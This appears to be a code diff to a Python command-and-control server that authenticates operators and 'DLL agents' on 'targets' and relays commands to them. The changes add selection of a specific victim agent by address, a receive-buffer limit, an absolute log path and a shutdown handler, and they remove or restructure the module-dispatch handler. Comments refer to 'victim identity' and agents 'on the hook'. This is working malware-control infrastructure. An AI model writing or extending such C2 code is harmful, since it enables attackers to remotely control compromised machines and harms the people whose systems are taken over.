@@ -15,6 +15,7 @@ import json
 import logging
 import os
 import queue
+import signal
 import socket
 import ssl
 import sys
@@ -34,7 +35,7 @@ logging.basicConfig(
     format="%(asctime)s [%(levelname)s] %(message)s",
     handlers=[
         logging.StreamHandler(sys.stdout),
-        logging.FileHandler("c2_server.log", encoding="utf-8"),
+        logging.FileHandler(os.path.join(os.path.dirname(os.path.abspath(__file__)), "c2_server.log"), encoding="utf-8"),
     ],
 )
 log = logging.getLogger("c2_server")
@@ -71,14 +72,28 @@ def agent_connected() -> bool:
         return bool(_agents)
 
 
-def relay_to_agent(cmd: dict, timeout: float = 30.0) -> dict:
-    """Forward a command to the first connected DLL agent and return its response."""
+def relay_to_agent(cmd: dict, timeout: float = 30.0,
+                   target: str | None = None) -> dict:
+    """Forward a command to a connected DLL agent and return its response.
+
+    target: optional "ip:port" peer string. If omitted, uses the first agent.
+    """
     with _agents_lock:
         agents = list(_agents)
     if not agents:
         return {"status": "error",
                 "message": "No agent connected — is the DLL running on the target?"}
-    return agents[0].forward(cmd, timeout=timeout)
+    if target:
+        match = [a for a in agents if f"{a.addr[0]}:{a.addr[1]}" == target]
+        if not match:
+            peers = [f"{a.addr[0]}:{a.addr[1]}" for a in agents]
+            return {"status": "error",
+                    "message": f"No agent with target={target!r}. "
+                               f"Connected: {peers}"}
+        agent = match[0]
+    else:
+        agent = agents[0]
+    return agent.forward(cmd, timeout=timeout)
 
 
 # ──────────────────────────────────────────────────────────────────────
@@ -126,79 +141,16 @@ class ClientHandler(threading.Thread):
             if not chunk:
                 break
             buf += chunk
+            if len(buf) > 1_048_576:
+                log.warning("Buffer size limit exceeded for %s:%s — closing connection",
+                            *self.addr)
+                break
 
             while b"\n" in buf:
                 line, buf = buf.split(b"\n", 1)
                 if not line.strip():
                     continue
                 self._handle_line(line)
-
-    # ------------------------------------------------------------------
-    def _handle_line(self, raw: bytes):
-        try:
-            msg = json.loads(raw.decode("utf-8"))
-        except (json.JSONDecodeError, UnicodeDecodeError) as exc:
-            self._send({"status": "error", "message": f"Invalid JSON: {exc}"})
-            return
-
-        # ── Auth ───────────────────────────────────────────────────────
-        if not self.authed:
-            token = msg.get("token", "")
-            if token != _AUTH_TOKEN:
-                log.warning("Auth failure from %s:%s", *self.addr)
-                self._send({"status": "error", "message": "Authentication failed"})
-                return
-            self.role   = msg.get("role", "operator")
-            self.authed = True
-            self._register()
-            if self.role == "agent":
-                # Tell every operator a target just arrived — closes the
-                # "agent connected but nobody notices" gap.
-                self._broadcast_to_operators({
-                    "event":   "agent_joined",
-                    "peer":    f"{self.addr[0]}:{self.addr[1]}",
-                    "message": f"New agent connected from {self.addr[0]}:{self.addr[1]}",
-                })
-            log.info("Authenticated: %s:%s  role=%s", *self.addr, self.role)
-            self._send({"status": "ok", "message": f"Authenticated as {self.role}"})
-            if self.role == "operator":
-                # Late-joining operators: tell them which agents are ALREADY
-                # on the hook, so victim identity doesn't depend on having
-                # witnessed the agent_joined moment.
-                with _agents_lock:
-                    peers = [f"{h.addr[0]}:{h.addr[1]}" for h in _agents]
-                self._send({"event": "agent_snapshot", "peers": peers})
-            return
-
-        # ── Agent push event → broadcast to all operators ──────────────
-        if "event" in msg:
-            event_type = msg.get("event", "?")
-            log.info("Push event %r from agent %s:%s", event_type, *self.addr)
-            self._broadcast_to_operators(msg)
-            return  # agents don't expect a response for push messages
-
-        # ── Operator command → module dispatch ─────────────────────────
-        module_name = msg.get("module", "")
-        payload     = msg.get("payload", {})
-
-        module = MODULES.get(module_name)
-        if module is None:
-            self._send({
-                "status":  "error",
-                "message": f"Unknown module: {module_name!r}. "
-                           f"Available: {list(MODULES.keys())}",
-            })
-            return
-
-        log.info("Dispatch module=%r action=%r by %s:%s",
-                 module_name, payload.get("action"), *self.addr)
-        try:
-            result = module.handle(payload)
-        except Exception as exc:
-            log.exception("Module %r raised: %s", module_name, exc)
-            result = {"status": "error", "message": str(exc)}
-
-        self._send(result)
 
     # ------------------------------------------------------------------
     def _register(self):
@@ -305,6 +257,8 @@ class ClientHandler(threading.Thread):
                 log.exception("Module %r raised: %s", module_name, exc)
                 return {"status": "error", "message": str(exc)}
 
+        # "where": "server" forces execution on this host (C2 operator machine),
+        # bypassing relay to the agent even when one is connected.
         if msg.get("where") == "server":
             # Explicit opt-in: answer from this (operator) host even with a
             # live target agent connected.
@@ -403,6 +357,7 @@ class C2Server:
 
     def _accept_loop(self):
         assert self._server_sock is not None
+        signal.signal(signal.SIGTERM, lambda s, f: (_ for _ in ()).throw(KeyboardInterrupt))
         try:
             while True:
                 conn, addr = self._server_sock.accept()
